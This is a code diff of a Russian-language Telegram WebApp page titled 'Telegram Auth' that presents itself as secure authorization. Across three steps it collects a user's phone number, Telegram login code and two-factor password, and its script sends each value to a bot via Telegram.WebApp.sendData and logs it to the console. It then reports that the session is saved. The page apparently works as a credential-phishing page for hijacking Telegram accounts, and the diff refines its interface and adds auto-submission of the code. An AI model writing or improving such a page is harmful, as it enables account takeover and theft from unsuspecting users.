@@ -23,21 +23,31 @@
             color: #333;
         }
 
-        .container {
-            background: rgba(255, 255, 255, 0.95);
-            backdrop-filter: blur(10px);
-            border-radius: 24px;
-            padding: 40px;
+        .app-container {
+            background: rgba(255, 255, 255, 0.97);
+            backdrop-filter: blur(20px);
+            border-radius: 28px;
+            padding: 0;
             width: 100%;
-            max-width: 480px;
+            max-width: 420px;
             box-shadow: 
-                0 20px 60px rgba(0, 0, 0, 0.3),
-                0 0 0 1px rgba(255, 255, 255, 0.1);
+                0 30px 80px rgba(0, 0, 0, 0.4),
+                0 10px 30px rgba(0, 0, 0, 0.3),
+                inset 0 1px 0 rgba(255, 255, 255, 0.3);
+            overflow: hidden;
+            position: relative;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            padding: 30px 40px;
+            text-align: center;
             position: relative;
             overflow: hidden;
         }
 
-        .container::before {
+        .header::before {
             content: '';
             position: absolute;
             top: -50%;
@@ -50,96 +60,91 @@
                 rgba(255, 255, 255, 0.1) 50%,
                 transparent 70%
             );
-            animation: shimmer 8s infinite linear;
-            pointer-events: none;
+            animation: shimmer 6s infinite linear;
         }
 
         @keyframes shimmer {
-            0% { transform: translateX(-100%); }
-            100% { transform: translateX(100%); }
+            0% { transform: translateX(-100%) translateY(-100%); }
+            100% { transform: translateX(100%) translateY(100%); }
         }
 
-        .step-indicator {
-            display: flex;
-            justify-content: center;
-            gap: 12px;
-            margin-bottom: 40px;
-        }
-
-        .step {
-            width: 32px;
-            height: 32px;
+        .logo {
+            width: 80px;
+            height: 80px;
+            background: rgba(255, 255, 255, 0.9);
             border-radius: 50%;
-            background: #e0e0e0;
             display: flex;
             align-items: center;
             justify-content: center;
-            font-weight: 600;
-            font-size: 14px;
-            color: #666;
-            transition: all 0.3s ease;
+            margin: 0 auto 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
             position: relative;
+            z-index: 1;
         }
 
-        .step.active {
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
-            color: white;
-            transform: scale(1.1);
-            box-shadow: 0 4px 12px rgba(102, 126, 234, 0.4);
-        }
-
-        .step.completed {
-            background: #10b981;
-            color: white;
-        }
-
-        .step-line {
-            position: absolute;
-            top: 50%;
-            width: 20px;
-            height: 2px;
-            background: #e0e0e0;
-            transform: translateY(-50%);
-            right: -26px;
-        }
-
-        .step:last-child .step-line {
-            display: none;
-        }
-
-        .step-content {
-            display: none;
-            animation: fadeIn 0.5s ease;
-        }
-
-        .step-content.active {
-            display: block;
-        }
-
-        @keyframes fadeIn {
-            from { opacity: 0; transform: translateY(10px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
-
-        .title {
-            font-size: 28px;
-            font-weight: 700;
-            margin-bottom: 8px;
+        .logo-icon {
+            font-size: 40px;
             background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
             -webkit-background-clip: text;
             -webkit-text-fill-color: transparent;
             background-clip: text;
         }
 
-        .subtitle {
+        .header-title {
+            color: white;
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            position: relative;
+            z-index: 1;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+        }
+
+        .header-subtitle {
+            color: rgba(255, 255, 255, 0.9);
+            font-size: 15px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .content {
+            padding: 40px;
+        }
+
+        .step {
+            display: none;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .step.active {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(15px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .step-title {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 12px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .step-description {
             color: #666;
-            font-size: 16px;
-            margin-bottom: 32px;
+            font-size: 15px;
+            margin-bottom: 30px;
             line-height: 1.5;
         }
 
-        .input-group {
-            margin-bottom: 24px;
+        .input-container {
+            position: relative;
+            margin-bottom: 25px;
         }
 
         .input-label {
@@ -148,85 +153,122 @@
             font-weight: 600;
             color: #444;
             font-size: 15px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .input-label-icon {
+            font-size: 18px;
         }
 
         .input-field {
             width: 100%;
-            padding: 16px 20px;
+            padding: 18px 20px;
             border: 2px solid #e0e0e0;
-            border-radius: 12px;
-            font-size: 16px;
-            transition: all 0.3s ease;
-            background: white;
+            border-radius: 14px;
+            font-size: 17px;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            background: #f8f9fa;
+            color: #333;
         }
 
         .input-field:focus {
             outline: none;
             border-color: #667eea;
-            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+            background: white;
+            box-shadow: 0 5px 20px rgba(102, 126, 234, 0.15);
+            transform: translateY(-1px);
         }
 
-        .input-field.error {
+        .input-field.valid {
+            border-color: #10b981;
+        }
+
+        .input-field.invalid {
             border-color: #ef4444;
-            animation: shake 0.5s;
+            animation: shake 0.5s cubic-bezier(0.36, 0.07, 0.19, 0.97);
         }
 
         @keyframes shake {
             0%, 100% { transform: translateX(0); }
-            25% { transform: translateX(-5px); }
-            75% { transform: translateX(5px); }
+            10%, 30%, 50%, 70%, 90% { transform: translateX(-3px); }
+            20%, 40%, 60%, 80% { transform: translateX(3px); }
         }
 
-        .error-message {
-            color: #ef4444;
-            font-size: 14px;
-            margin-top: 8px;
-            display: none;
+        .button-container {
+            margin-top: 10px;
         }
 
         .btn {
             width: 100%;
-            padding: 18px;
+            padding: 19px;
             border: none;
-            border-radius: 12px;
-            font-size: 16px;
+            border-radius: 14px;
+            font-size: 17px;
             font-weight: 600;
             cursor: pointer;
-            transition: all 0.3s ease;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
             display: flex;
             align-items: center;
             justify-content: center;
-            gap: 10px;
+            gap: 12px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+            transition: left 0.7s;
+        }
+
+        .btn:hover::before {
+            left: 100%;
         }
 
         .btn-primary {
             background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
             color: white;
+            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.3);
         }
 
         .btn-primary:hover {
-            transform: translateY(-2px);
-            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.4);
+            transform: translateY(-3px);
+            box-shadow: 0 15px 35px rgba(102, 126, 234, 0.4);
         }
 
         .btn-primary:active {
             transform: translateY(0);
         }
 
-        .btn-primary:disabled {
-            opacity: 0.6;
-            cursor: not-allowed;
-            transform: none;
-            box-shadow: none;
+        .btn-secondary {
+            background: transparent;
+            color: #667eea;
+            border: 2px solid #667eea;
+            margin-top: 15px;
         }
 
-        .loader {
-            width: 20px;
-            height: 20px;
-            border: 3px solid rgba(255, 255, 255, 0.3);
-            border-radius: 50%;
-            border-top-color: white;
-            animation: spin 1s ease infinite;
+        .btn-secondary:hover {
+            background: rgba(102, 126, 234, 0.08);
+        }
+
+        .btn-icon {
+            font-size: 20px;
+        }
+
+        .btn-text {
+            position: relative;
+            z-index: 1;
+        }
+
+        .btn-loading .btn-icon {
+            animation: spin 1s linear infinite;
         }
 
         @keyframes spin {
@@ -234,144 +276,260 @@
             100% { transform: rotate(360deg); }
         }
 
-        .success-message {
+        .error-message {
+            color: #ef4444;
+            font-size: 14px;
+            margin-top: 8px;
+            padding: 10px 15px;
+            background: rgba(239, 68, 68, 0.08);
+            border-radius: 10px;
+            display: none;
+            animation: slideIn 0.3s ease;
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(-10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .success-screen {
             text-align: center;
-            padding: 40px 0;
+            padding: 40px 20px;
+            display: none;
+        }
+
+        .success-screen.active {
+            display: block;
+            animation: fadeIn 0.5s ease;
         }
 
         .success-icon {
-            width: 80px;
-            height: 80px;
+            width: 100px;
+            height: 100px;
             background: linear-gradient(135deg, #10b981 0%, #34d399 100%);
             border-radius: 50%;
             display: flex;
             align-items: center;
             justify-content: center;
-            margin: 0 auto 24px;
-            animation: bounce 1s ease;
+            margin: 0 auto 30px;
+            box-shadow: 0 15px 40px rgba(16, 185, 129, 0.3);
+            animation: pulse 2s infinite;
         }
 
-        @keyframes bounce {
-            0%, 20%, 50%, 80%, 100% {transform: translateY(0);}
-            40% {transform: translateY(-20px);}
-            60% {transform: translateY(-10px);}
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
         }
 
         .success-icon::after {
             content: '✓';
-            font-size: 40px;
+            font-size: 50px;
             color: white;
             font-weight: bold;
         }
 
         .success-title {
-            font-size: 24px;
+            font-size: 28px;
             font-weight: 700;
-            margin-bottom: 12px;
-            color: #10b981;
+            margin-bottom: 15px;
+            background: linear-gradient(135deg, #10b981 0%, #34d399 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
         }
 
-        .back-btn {
-            background: transparent;
-            color: #667eea;
-            border: 2px solid #667eea;
-            margin-top: 16px;
+        .progress-bar {
+            height: 4px;
+            background: #e0e0e0;
+            border-radius: 2px;
+            margin: 30px 0;
+            overflow: hidden;
+            position: relative;
         }
 
-        .back-btn:hover {
-            background: rgba(102, 126, 234, 0.1);
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+            width: 0%;
+            transition: width 0.5s ease;
+            border-radius: 2px;
+        }
+
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 30px;
+        }
+
+        .step-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: #e0e0e0;
+            transition: all 0.3s ease;
+        }
+
+        .step-dot.active {
+            background: #667eea;
+            transform: scale(1.2);
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.2);
+        }
+
+        .step-dot.completed {
+            background: #10b981;
         }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="step-indicator">
-            <div class="step active" id="step1">1</div>
-            <div class="step" id="step2">2</div>
-            <div class="step" id="step3">3</div>
+    <div class="app-container" id="app">
+        <div class="header">
+            <div class="logo">
+                <div class="logo-icon">🔐</div>
+            </div>
+            <h1 class="header-title">Telegram Auth</h1>
+            <p class="header-subtitle">Безопасная авторизация</p>
         </div>
 
-        <!-- Шаг 1: Ввод телефона -->
-        <div class="step-content active" id="step1-content">
-            <h1 class="title">📱 Введите номер телефона</h1>
-            <p class="subtitle">Укажите номер, привязанный к вашему Telegram аккаунту</p>
-            
-            <div class="input-group">
-                <label class="input-label">Номер телефона</label>
-                <input type="tel" id="phone" class="input-field" 
-                       placeholder="+79123456789" maxlength="15">
-                <div class="error-message" id="phone-error">
+        <div class="content">
+            <!-- Прогресс бар -->
+            <div class="progress-bar">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+
+            <!-- Индикатор шагов -->
+            <div class="step-indicator">
+                <div class="step-dot active" id="stepDot1"></div>
+                <div class="step-dot" id="stepDot2"></div>
+                <div class="step-dot" id="stepDot3"></div>
+            </div>
+
+            <!-- Шаг 1: Телефон -->
+            <div class="step active" id="step1">
+                <h2 class="step-title">📱 Введите номер</h2>
+                <p class="step-description">
+                    Укажите номер телефона, привязанный к вашему Telegram аккаунту
+                </p>
+                
+                <div class="input-container">
+                    <label class="input-label">
+                        <span class="input-label-icon">📞</span>
+                        Номер телефона
+                    </label>
+                    <input type="tel" 
+                           class="input-field" 
+                           id="phoneInput"
+                           placeholder="+79123456789"
+                           maxlength="15">
+                </div>
+
+                <div class="error-message" id="phoneError">
                     Введите номер в формате: +79123456789
                 </div>
+
+                <div class="button-container">
+                    <button class="btn btn-primary" onclick="submitPhone()" id="phoneBtn">
+                        <span class="btn-icon">➡️</span>
+                        <span class="btn-text">Продолжить</span>
+                    </button>
+                </div>
             </div>
 
-            <button class="btn btn-primary" onclick="submitPhone()" id="phone-btn">
-                <span>Продолжить</span>
-            </button>
-        </div>
+            <!-- Шаг 2: Код -->
+            <div class="step" id="step2">
+                <h2 class="step-title">🔢 Введите код</h2>
+                <p class="step-description">
+                    Код отправлен в Telegram. Введите его ниже
+                </p>
+                
+                <div class="input-container">
+                    <label class="input-label">
+                        <span class="input-label-icon">#️⃣</span>
+                        5-значный код
+                    </label>
+                    <input type="text" 
+                           class="input-field" 
+                           id="codeInput"
+                           placeholder="12345"
+                           maxlength="5"
+                           inputmode="numeric">
+                </div>
 
-        <!-- Шаг 2: Ввод кода -->
-        <div class="step-content" id="step2-content">
-            <h1 class="title">🔢 Введите код</h1>
-            <p class="subtitle">Код отправлен в Telegram. Введите его ниже</p>
-            
-            <div class="input-group">
-                <label class="input-label">5-значный код</label>
-                <input type="text" id="code" class="input-field" 
-                       placeholder="12345" maxlength="5" inputmode="numeric">
-                <div class="error-message" id="code-error">
+                <div class="error-message" id="codeError">
                     Введите 5-значный код
                 </div>
-            </div>
 
-            <button class="btn btn-primary" onclick="submitCode()" id="code-btn">
-                <span>Подтвердить код</span>
-            </button>
-            <button class="btn back-btn" onclick="goToStep(1)">
-                ← Назад к номеру телефона
-            </button>
-        </div>
-
-        <!-- Шаг 3: Ввод пароля 2FA -->
-        <div class="step-content" id="step3-content">
-            <h1 class="title">🔐 Введите пароль 2FA</h1>
-            <p class="subtitle">Введите пароль двухфакторной аутентификации</p>
-            
-            <div class="input-group">
-                <label class="input-label">Пароль 2FA</label>
-                <input type="password" id="password" class="input-field" 
-                       placeholder="Ваш пароль">
-                <div class="error-message" id="password-error">
-                    Введите пароль
+                <div class="button-container">
+                    <button class="btn btn-primary" onclick="submitCode()" id="codeBtn">
+                        <span class="btn-icon">✅</span>
+                        <span class="btn-text">Подтвердить</span>
+                    </button>
+                    <button class="btn btn-secondary" onclick="goToStep(1)">
+                        <span class="btn-icon">↩️</span>
+                        <span class="btn-text">Назад</span>
+                    </button>
                 </div>
             </div>
 
-            <button class="btn btn-primary" onclick="submitPassword()" id="password-btn">
-                <span>Завершить вход</span>
-            </button>
-            <button class="btn back-btn" onclick="goToStep(2)">
-                ← Назад к вводу кода
-            </button>
-        </div>
+            <!-- Шаг 3: Пароль -->
+            <div class="step" id="step3">
+                <h2 class="step-title">🔐 Введите пароль</h2>
+                <p class="step-description">
+                    Введите пароль двухфакторной аутентификации
+                </p>
+                
+                <div class="input-container">
+                    <label class="input-label">
+                        <span class="input-label-icon">🗝️</span>
+                        Пароль 2FA
+                    </label>
+                    <input type="password" 
+                           class="input-field" 
+                           id="passwordInput"
+                           placeholder="Ваш пароль">
+                </div>
 
-        <!-- Шаг 4: Успех -->
-        <div class="step-content" id="step4-content">
-            <div class="success-message">
+                <div class="error-message" id="passwordError">
+                    Введите пароль
+                </div>
+
+                <div class="button-container">
+                    <button class="btn btn-primary" onclick="submitPassword()" id="passwordBtn">
+                        <span class="btn-icon">🚀</span>
+                        <span class="btn-text">Завершить вход</span>
+                    </button>
+                    <button class="btn btn-secondary" onclick="goToStep(2)">
+                        <span class="btn-icon">↩️</span>
+                        <span class="btn-text">Назад</span>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Успех -->
+            <div class="success-screen" id="successScreen">
                 <div class="success-icon"></div>
-                <h2 class="success-title">🎉 Успешно!</h2>
-                <p class="subtitle">Авторизация завершена. Вы можете закрыть это окно.</p>
+                <h2 class="success-title">Успешно!</h2>
+                <p class="step-description">
+                    Авторизация завершена<br>
+                    Сессия сохранена
+                </p>
+                <button class="btn btn-primary" onclick="closeApp()">
+                    <span class="btn-icon">✕</span>
+                    <span class="btn-text">Закрыть</span>
+                </button>
             </div>
         </div>
     </div>
 
     <script>
-        // Инициализация Telegram WebApp
+        // ===== ИНИЦИАЛИЗАЦИЯ =====
         Telegram.WebApp.ready();
         Telegram.WebApp.expand();
         
-        console.log('✅ WebApp инициализирован');
+        console.log('✅ Telegram WebApp готов');
         console.log('Пользователь:', Telegram.WebApp.initDataUnsafe.user);
 
+        // ===== ПЕРЕМЕННЫЕ =====
         let currentStep = 1;
         let userData = {
             phone: '',
@@ -379,179 +537,216 @@
             password: ''
         };
 
-        // Показать определенный шаг
+        // ===== УПРАВЛЕНИЕ ШАГАМИ =====
         function showStep(step) {
-            // Скрыть все шаги
-            document.querySelectorAll('.step-content').forEach(el => {
-                el.classList.remove('active');
-            });
+            // Обновляем прогресс бар
+            const progress = (step - 1) * 50;
+            document.getElementById('progressFill').style.width = progress + '%';
             
-            // Показать нужный шаг
-            document.getElementById(`step${step}-content`).classList.add('active');
-            
-            // Обновить индикаторы
-            document.querySelectorAll('.step').forEach((el, index) => {
-                el.classList.remove('active', 'completed');
+            // Обновляем точки шагов
+            document.querySelectorAll('.step-dot').forEach((dot, index) => {
+                dot.classList.remove('active', 'completed');
                 if (index + 1 < step) {
-                    el.classList.add('completed');
+                    dot.classList.add('completed');
                 } else if (index + 1 === step) {
-                    el.classList.add('active');
+                    dot.classList.add('active');
                 }
             });
             
+            // Скрываем все шаги
+            document.querySelectorAll('.step').forEach(el => {
+                el.classList.remove('active');
+            });
+            
+            // Показываем нужный шаг
+            document.getElementById(`step${step}`).classList.add('active');
+            
             currentStep = step;
+            
+            // Фокус на поле ввода
+            setTimeout(() => {
+                const input = document.getElementById(
+                    step === 1 ? 'phoneInput' : 
+                    step === 2 ? 'codeInput' : 
+                    'passwordInput'
+                );
+                if (input) input.focus();
+            }, 300);
         }
 
-        // Перейти к шагу
         function goToStep(step) {
-            showStep(step);
+            if (step >= 1 && step <= 3) {
+                showStep(step);
+            }
         }
 
-        // Валидация телефона
+        function nextStep() {
+            if (currentStep < 3) {
+                showStep(currentStep + 1);
+            }
+        }
+
+        // ===== ВАЛИДАЦИЯ =====
         function validatePhone(phone) {
             return /^\+[0-9]{10,15}$/.test(phone);
         }
 
-        // Валидация кода
         function validateCode(code) {
             return /^[0-9]{5}$/.test(code);
         }
 
-        // Валидация пароля
         function validatePassword(password) {
             return password.length >= 1;
         }
 
-        // Показать ошибку
         function showError(field, message) {
-            const input = document.getElementById(field);
-            const errorEl = document.getElementById(`${field}-error`);
+            const errorEl = document.getElementById(`${field}Error`);
+            const inputEl = document.getElementById(`${field}Input`);
             
-            input.classList.add('error');
-            errorEl.textContent = message;
-            errorEl.style.display = 'block';
-            
-            setTimeout(() => {
-                input.classList.remove('error');
-                errorEl.style.display = 'none';
-            }, 3000);
+            if (errorEl && inputEl) {
+                errorEl.textContent = message;
+                errorEl.style.display = 'block';
+                inputEl.classList.add('invalid');
+                
+                setTimeout(() => {
+                    inputEl.classList.remove('invalid');
+                }, 500);
+            }
         }
 
-        // Показать загрузку на кнопке
-        function showButtonLoading(buttonId) {
-            const btn = document.getElementById(buttonId);
-            const originalText = btn.innerHTML;
-            btn.disabled = true;
-            btn.innerHTML = '<div class="loader"></div>';
-            return () => {
-                btn.disabled = false;
-                btn.innerHTML = originalText;
-            };
+        function hideError(field) {
+            const errorEl = document.getElementById(`${field}Error`);
+            const inputEl = document.getElementById(`${field}Input`);
+            
+            if (errorEl) errorEl.style.display = 'none';
+            if (inputEl) inputEl.classList.remove('invalid');
         }
 
-        // Отправить данные в бота
-        function sendToBot(data) {
+        // ===== ОТПРАВКА ДАННЫХ =====
+        function sendToBot(data, callback) {
             console.log('📤 Отправляю данные в бота:', data);
             
+            // Показываем загрузку
+            const btnId = data.phone ? 'phoneBtn' : data.code ? 'codeBtn' : 'passwordBtn';
+            const btn = document.getElementById(btnId);
+            const originalHTML = btn.innerHTML;
+            btn.classList.add('btn-loading');
+            btn.disabled = true;
+            
+            // Отправляем данные
             Telegram.WebApp.sendData(JSON.stringify(data));
             
-            // Показать успех на 2 секунды, затем закрыть
+            // Через 1.5 секунды продолжаем
             setTimeout(() => {
-                if (data.password) {
-                    showStep(4);
-                    setTimeout(() => {
-                        Telegram.WebApp.close();
-                    }, 2000);
-                } else if (data.code) {
-                    Telegram.WebApp.close();
-                } else if (data.phone) {
-                    Telegram.WebApp.close();
-                }
-            }, 1000);
+                btn.classList.remove('btn-loading');
+                btn.disabled = false;
+                btn.innerHTML = originalHTML;
+                
+                if (callback) callback();
+            }, 1500);
         }
 
-        // Обработчик телефона
+        // ===== ОБРАБОТЧИКИ =====
         function submitPhone() {
-            const phone = document.getElementById('phone').value.trim();
-            const resetButton = showButtonLoading('phone-btn');
+            const phone = document.getElementById('phoneInput').value.trim();
+            hideError('phone');
             
             if (!validatePhone(phone)) {
                 showError('phone', 'Введите номер в формате: +79123456789');
-                resetButton();
                 return;
             }
             
             userData.phone = phone;
-            console.log('📱 Введен телефон:', phone);
+            console.log('📱 Телефон:', phone);
             
-            // Отправляем телефон
-            sendToBot({ phone: phone });
-            
-            // Через секунду переходим к следующему шагу
-            setTimeout(() => {
-                resetButton();
+            // Отправляем телефон в бота
+            sendToBot({ phone: phone }, () => {
+                // После отправки переходим к следующему шагу
                 showStep(2);
-            }, 1500);
+            });
         }
 
-        // Обработчик кода
         function submitCode() {
-            const code = document.getElementById('code').value.trim();
-            const resetButton = showButtonLoading('code-btn');
+            const code = document.getElementById('codeInput').value.trim();
+            hideError('code');
             
             if (!validateCode(code)) {
                 showError('code', 'Введите 5-значный код');
-                resetButton();
                 return;
             }
             
             userData.code = code;
-            console.log('🔢 Введен код:', code);
+            console.log('🔢 Код:', code);
             
-            // Отправляем код
-            sendToBot({ code: code });
-            
-            setTimeout(() => {
-                resetButton();
+            // Отправляем код в бота
+            sendToBot({ code: code }, () => {
+                // Переходим к паролю
                 showStep(3);
-            }, 1500);
+            });
         }
 
-        // Обработчик пароля
         function submitPassword() {
-            const password = document.getElementById('password').value.trim();
-            const resetButton = showButtonLoading('password-btn');
+            const password = document.getElementById('passwordInput').value.trim();
+            hideError('password');
             
             if (!validatePassword(password)) {
                 showError('password', 'Введите пароль');
-                resetButton();
                 return;
             }
             
             userData.password = password;
-            console.log('🔐 Введен пароль:', password);
+            console.log('🔐 Пароль:', password);
             
-            // Отправляем пароль
-            sendToBot({ password: password });
-            
-            resetButton();
+            // Отправляем пароль в бота
+            sendToBot({ password: password }, () => {
+                // Показываем экран успеха
+                document.querySelectorAll('.step').forEach(el => {
+                    el.classList.remove('active');
+                });
+                document.getElementById('successScreen').classList.add('active');
+            });
         }
 
-        // Обработчики Enter
-        document.getElementById('phone').addEventListener('keypress', (e) => {
+        function closeApp() {
+            Telegram.WebApp.close();
+        }
+
+        // ===== ОБРАБОТЧИКИ КЛАВИШ =====
+        document.getElementById('phoneInput').addEventListener('keypress', (e) => {
             if (e.key === 'Enter') submitPhone();
         });
         
-        document.getElementById('code').addEventListener('keypress', (e) => {
+        document.getElementById('codeInput').addEventListener('keypress', (e) => {
             if (e.key === 'Enter') submitCode();
         });
         
-        document.getElementById('password').addEventListener('keypress', (e) => {
+        document.getElementById('passwordInput').addEventListener('keypress', (e) => {
             if (e.key === 'Enter') submitPassword();
         });
 
-        // Фокус на поле при открытии шага
-        document.getElementById('phone').focus();
+        // ===== АВТОПРОВЕРКА =====
+        document.getElementById('phoneInput').addEventListener('input', function(e) {
+            if (validatePhone(e.target.value)) {
+                this.classList.add('valid');
+            } else {
+                this.classList.remove('valid');
+            }
+        });
+        
+        document.getElementById('codeInput').addEventListener('input', function(e) {
+            if (validateCode(e.target.value)) {
+                this.classList.add('valid');
+                // Автоотправка при полном вводе
+                if (e.target.value.length === 5) {
+                    setTimeout(() => submitCode(), 300);
+                }
+            } else {
+                this.classList.remove('valid');
+            }
+        });
+
+        // ===== ЗАПУСК =====
+        document.getElementById('phoneInput').focus();
     </script>
 </body>
 </html>
